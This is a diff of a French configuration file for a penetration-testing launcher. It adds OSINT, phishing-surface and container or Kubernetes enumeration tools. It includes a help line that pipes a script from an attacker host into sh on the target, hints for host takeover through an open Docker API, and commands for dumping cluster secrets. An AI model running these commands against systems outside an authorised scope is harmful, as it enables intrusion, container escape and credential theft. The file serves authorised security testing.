@@ -5,7 +5,7 @@
 #
 #   id          identifiant unique
 #   name        nom affiché sur le bouton
-#   phase       recon | enum | ad | exploits | access | pivot | post | wifi | cloud
+#   phase       osint | recon | enum | ad | exploits | access | pivot | post | wifi | cloud
 #   needs       binaire requis (vérifié avec `which`)
 #   cmd         commande, découpée comme un shell (shlex) PUIS remplie :
 #               chaque {variable} reste UN SEUL argument, pas d'injection possible.
@@ -35,9 +35,12 @@
 #   {aws_profile}   profil AWS (aws configure --profile …)   {pacu_session} session Pacu du workspace
 #   {cloud_domain}  domaine du client (contoso.com)          {cloud_keyword} mot-clé des buckets (contoso)
 #   {cloud_tenant}  tenant Entra ID (GUID ou contoso.onmicrosoft.com)   {bucket} nom d'un bucket S3
+#   {docker_port} {k8s_port} {k8s_token}  API Docker / Kubernetes exposées (onglet Énumération)
+#   {osint_domain} domaine de l'organisation   {github_org} organisation GitHub   {email} adresse pro (OSINT)
 #   {out_dir} {out_name}  dossier et nom de base du job (outils qui les veulent séparés, ex : Prowler)
 #
 #   hardware  (optionnel) matériel conseillé : monitor | injection | laptop | gpu | none
+#   nobounty  (optionnel) true : masqué et refusé en mode bug bounty
 #   access    (onglet Cloud) identifiants nécessaires : anon | aws | azure | azcli | token
 #             -> badge 🌐 / 🔑 ; un outil aws / azcli ne part que si « Qui suis-je » a confirmé
 #                que le compte est dans le scope cloud
@@ -74,6 +77,10 @@ defaults:
   deauth_count: "5"
   client: ""
   capture: ""
+  # Conteneurs : ports des API Docker / Kubernetes, jeton de compte de service (vide = anonyme)
+  docker_port: "2375"
+  k8s_port: "6443"
+  k8s_token: ""
   # Cloud : profil AWS utilisé par défaut (aws configure --profile <nom>)
   aws_profile: default
 
@@ -205,6 +212,7 @@ playbooks:
       - tool: nmap-vuln
 
 phases:
+  osint: OSINT
   recon: Recon
   enum: Énumération
   ad: Active Directory
@@ -216,6 +224,58 @@ phases:
   cloud: Cloud
 
 tools:
+  # ── OSINT : l'organisation en sources ouvertes (domaines et GitHub du scope OSINT) ─
+  - id: osint-harvester
+    name: Adresses et sous-domaines (theHarvester)
+    phase: osint
+    needs: theHarvester
+    cmd: theHarvester -d {osint_domain} {options} -f {out}
+    parser: harvester
+    help: "Adresses e-mail et noms d'hôtes publics du domaine (certificats, moteurs de recherche, bases passives). Rien n'est envoyé au client. Les adresses donnent le format des identifiants (prenom.nom…) pour la liste d'utilisateurs."
+    options:
+      - {id: passive, label: "Sources sans clé d'API (crtsh, certspotter, duckduckgo, hackertarget, otx, rapiddns, urlscan)", args: "-b crtsh,certspotter,duckduckgo,hackertarget,otx,rapiddns,urlscan", group: sources, default: true}
+      - {id: all, label: "Toutes les sources (-b all : celles qui demandent une clé sont sautées)", args: "-b all", group: sources}
+      - {id: limit, label: "500 résultats par source au plus (-l 500)", args: "-l 500"}
+    highlight:
+      - '@'
+
+  - id: osint-mail
+    name: Usurpation d'e-mail (SPF / DMARC)
+    phase: osint
+    needs: dig
+    cmd: chocoscan osint-mail --domain {osint_domain} -o {out}
+    parser: osintmail
+    help: "MX, SPF et DMARC du domaine : un e-mail « de » ce domaine arriverait-il en boîte de réception ? Utile pour une campagne de phishing autorisée, et un constat à part entière dans le rapport."
+    highlight:
+      - '^\[!\]'
+
+  - id: osint-trufflehog
+    name: Secrets sur GitHub (trufflehog)
+    phase: osint
+    needs: trufflehog
+    cmd: trufflehog github --org={github_org} --json --no-update {options}
+    parser: trufflehog
+    help: "Fouille l'historique des dépôts publics de l'organisation GitHub du scope à la recherche de clés et mots de passe, et vérifie s'ils marchent encore. Sans jeton, l'API GitHub limite vite - export GITHUB_TOKEN=… avant de lancer ChocoScan."
+    options:
+      - {id: verified, label: "Seulement les secrets qui marchent (--results=verified)", args: "--results=verified", group: results, default: true}
+      - {id: all, label: "Aussi les secrets non vérifiés (--results=verified,unknown,unverified)", args: "--results=verified,unknown,unverified", group: results}
+      - {id: issues, label: "Aussi les issues et pull requests (--issue-comments --pr-comments)", args: "--issue-comments --pr-comments"}
+    highlight:
+      - '"Verified":true'
+
+  - id: osint-holehe
+    name: Comptes d'une adresse pro (holehe)
+    phase: osint
+    needs: holehe
+    cmd: holehe {email} --only-used --no-color --no-clear {options}
+    parser: holehe
+    nobounty: true
+    help: "Sur quels services (Microsoft, Adobe, Dropbox…) une adresse PROFESSIONNELLE du scope a un compte : surface de phishing et de réutilisation de mot de passe. Adresses du domaine du client seulement, pas en bug bounty."
+    options:
+      - {id: np, label: "Sans récupération de mot de passe (-NP, plus discret)", args: "-NP", default: true}
+    highlight:
+      - '^\[\+\]'
+
   # ── Recon ──────────────────────────────────────────────────────────────────
   - id: nmap-quick
     name: Nmap rapide
@@ -622,6 +682,64 @@ tools:
       - {id: v1, label: "SNMP v1", args: "-v1", group: version}
       - {id: fast, label: "Délai court, 1 seul essai (-t 2 -r 1)", args: "-t 2 -r 1"}
       - {id: values, label: "Valeurs seulement (-Oqv)", args: "-Oqv"}
+
+  # ── Conteneurs : API Docker / Kubernetes exposées (vues par nmap) ──────────
+  - id: docker-api
+    name: API Docker exposée (docker -H)
+    phase: enum
+    needs: docker
+    cmd: docker -H tcp://{target}:{docker_port} {options}
+    help: "Port 2375 ouvert = API Docker sans authentification : lister les conteneurs et les images. Si elle répond, c'est root sur l'hôte (docker run -v /:/mnt). 2376 = TLS, souvent avec certificat client."
+    options:
+      - {id: version, label: "Version et OS de l'hôte (version)", args: "version", group: what, default: true}
+      - {id: ps, label: "Conteneurs, même arrêtés (ps -a)", args: "ps -a", group: what}
+      - {id: images, label: "Images (images)", args: "images", group: what}
+      - {id: info, label: "Détails de l'hôte (info)", args: "info", group: what}
+    highlight:
+      - 'Server:'
+      - 'OS/Arch'
+
+  - id: kubelet
+    name: Kubelet exposé (kubeletctl)
+    phase: enum
+    needs: kubeletctl
+    cmd: kubeletctl {options} -s {target} -i
+    help: "Port 10250 (HTTPS) ou 10255 (lecture seule) : un kubelet ouvert liste ses pods, et souvent laisse exécuter des commandes dedans. -i ignore ton propre ~/.kube/config."
+    options:
+      - {id: pods, label: "Pods du nœud (pods)", args: "pods", group: what, default: true}
+      - {id: running, label: "Pods en cours d'exécution (runningpods)", args: "runningpods", group: what}
+      - {id: rce, label: "Conteneurs où on peut exécuter (scan rce)", args: "scan rce", group: what}
+      - {id: http, label: "Port lecture seule 10255 en HTTP (--port 10255 --http)", args: "--port 10255 --http"}
+    highlight:
+      - '\+'
+
+  - id: k8s-api
+    name: API Kubernetes (kubectl)
+    phase: enum
+    needs: kubectl
+    cmd: kubectl --kubeconfig=/dev/null --server=https://{target}:{k8s_port} --insecure-skip-tls-verify=true --token={k8s_token} {options}
+    help: "Port 6443 (ou 8443) : ce que l'API autorise en anonyme, ou avec un jeton de compte de service volé dans un pod (/var/run/secrets/kubernetes.io/serviceaccount/token). Ta propre config kubectl n'est jamais utilisée."
+    options:
+      - {id: cani, label: "Mes droits (auth can-i --list)", args: "auth can-i --list", group: what, default: true}
+      - {id: ns, label: "Namespaces (get namespaces)", args: "get namespaces", group: what}
+      - {id: pods, label: "Pods de tous les namespaces (get pods -A)", args: "get pods -A -o wide", group: what}
+      - {id: secrets, label: "Secrets de tous les namespaces (get secrets -A)", args: "get secrets -A", group: what}
+      - {id: version, label: "Version du cluster (version)", args: "version", group: what}
+    highlight:
+      - '\*'
+      - 'secrets'
+      - 'create'
+
+  - id: etcd
+    name: etcd exposé (etcdctl)
+    phase: enum
+    needs: etcdctl
+    cmd: etcdctl --endpoints=http://{target}:2379 get / --prefix --keys-only {options}
+    help: "Port 2379 sans authentification : etcd contient tout l'état du cluster Kubernetes, secrets compris (/registry/secrets/…)."
+    options:
+      - {id: limit, label: "200 clés au plus (--limit=200)", args: "--limit=200", default: true}
+    highlight:
+      - '/registry/secrets'
 
   # ── Active Directory, sans compte (dans l'ordre d'une attaque) ───────────────
   - id: ldap-base
@@ -1064,7 +1182,7 @@ tools:
     phase: post
     needs: python3
     cmd: python3 -m http.server {http_port} -d {peas_dir}
-    help: "Sur la cible : curl http://LHOST:PORT/linpeas.sh | sh > /tmp/lp.txt"
+    help: "Sur la cible : curl http://LHOST:PORT/linpeas.sh | sh > /tmp/lp.txt. Range aussi deepce.sh et cdk (évasion de conteneur) dans ce dossier : boutons « Conteneur ? », « deepce » et « CDK » du shell."
 
   - id: chocoprivesc
     name: Analyser avec ChocoPrivesc
